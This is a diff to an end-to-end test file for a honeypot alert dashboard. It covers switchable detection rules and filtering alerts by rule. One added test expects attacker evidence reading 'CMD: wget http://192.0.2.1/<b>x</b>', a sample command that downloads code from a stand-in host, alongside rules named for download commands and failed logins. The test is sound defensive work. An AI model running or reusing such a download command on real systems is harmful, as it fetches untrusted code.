@@ -12,9 +12,9 @@ const search = async (page: Page, ip: string): Promise<void> => { await page.get
 test('failed logins raise an alert that appears with its evidence', async ({ page }) => {
   await page.setViewportSize(LAPTOP);
   await signIn(page, '/alerts?period=all');
-  await total(page, 3, 'alert');
+  await total(page, 4, 'alert');
   await search(page, '198.51.100.77');
-  await expect(page.getByText(/An alert is raised when one source IP fails to log in to one Cowrie honeypot 5 times within 60 seconds/)).toBeVisible();
+  await expect(page.getByText(/An alert is raised when the activity of one source IP meets a rule. All 30 rules are switched on./)).toBeVisible();
   await inspect(page, 'alerts-empty');
   lab('attack', '198.51.100.77', '4');
   await page.getByRole('button', { name: 'Refresh' }).click(); await settled(page);
@@ -53,7 +53,9 @@ test('failed logins raise an alert that appears with its evidence', async ({ pag
 test('settings are confirmed, protected from conflicting edits and used by detection', async ({ page }) => {
   await page.setViewportSize(LAPTOP);
   await signIn(page, '/alerts');
-  await page.getByRole('navigation', { name: 'Alert pages' }).getByRole('link', { name: 'Detection rule' }).click();
+  await page.getByRole('navigation', { name: 'Alert pages' }).getByRole('link', { name: 'Detection rules' }).click();
+  await expect(page.getByRole('heading', { level: 1, name: 'Detection rules' })).toBeVisible();
+  await page.getByRole('link', { name: 'Repeated failed authentication', exact: true }).click();
   await page.getByRole('textbox', { name: 'Failed logins' }).fill('1');
   await page.getByRole('button', { name: 'Save rule' }).click();
   await expect(page.getByText('Enter a whole number from 2 to 100.')).toBeVisible();
@@ -64,7 +66,7 @@ test('settings are confirmed, protected from conflicting edits and used by detec
   lab('settings', '9', '60');
   await page.getByRole('button', { name: 'Change rule' }).click();
   await expect(page.getByText(/^Not saved: the settings were changed by someone else/)).toBeVisible();
-  await expect(page.getByText(/an alert is raised after 9 failed logins/)).toBeVisible();
+  await expect(page.getByText(/an alert is raised by 9 failed logins/)).toBeVisible();
   await inspect(page, 'settings-conflict');
   await page.getByRole('button', { name: 'Save rule' }).click();
   await page.getByRole('button', { name: 'Change rule' }).click();
@@ -80,6 +82,30 @@ test('settings are confirmed, protected from conflicting edits and used by detec
   await page.getByRole('link', { name: 'Repeated failed authentication' }).first().click();
   await expect(card(page, 'How the rule was met')).toContainText('The rule now uses 3 failed logins within 120 seconds');
   await expect(card(page, 'Evidence events').locator('tbody tr')).toHaveCount(5);
+});
+test('rules can be switched off one by one, and alerts can be filtered by rule', async ({ page }) => {
+  await page.setViewportSize(LAPTOP);
+  await signIn(page, '/alerts/settings');
+  await expect(page.getByRole('switch')).toHaveCount(30);
+  await full(page, 'rules-laptop');
+  await page.setViewportSize(PHONE); await full(page, 'rules-phone'); await page.setViewportSize(LAPTOP);
+  await page.getByRole('switch', { name: 'Login accepted', exact: true }).click();
+  await expect(page.getByText(/^Login accepted is now switched off\./)).toBeVisible();
+  await page.reload();
+  await expect(page.getByRole('switch', { name: 'Login accepted', exact: true })).toHaveAttribute('aria-checked', 'false');
+  await expect(page.getByText('29 of 30 rules are switched on.')).toBeVisible();
+  lab('intrusion', '198.51.100.99');
+  await page.goto('/alerts'); await search(page, '198.51.100.99'); await total(page, 3, 'alert');
+  // The test before this one made three failed logins enough for the first rule.
+  await expect(page.getByRole('list', { name: 'Alerts' }).getByRole('link')).toHaveText(['Download command', 'Login accepted after failures', 'Repeated failed authentication']);
+  await page.getByRole('combobox', { name: 'Rule' }).selectOption({ label: 'Download command' }); await total(page, 1, 'alert');
+  await page.getByRole('link', { name: 'Download command' }).click();
+  await expect(card(page, 'Evidence events').getByText('CMD: wget http://192.0.2.1/<b>x</b>')).toBeVisible();
+  await full(page, 'alert-command');
+  await page.goBack(); await page.getByRole('combobox', { name: 'Rule' }).selectOption({ label: 'Login accepted after failures' });
+  await page.getByRole('link', { name: 'Login accepted after failures' }).click();
+  await expect(card(page, 'Evidence events').locator('tbody tr')).toHaveCount(4);
+  await full(page, 'alert-sequence');
 });
 test('an assessment goes from request to report, and can fail to', async ({ page }) => {
   test.setTimeout(90_000);
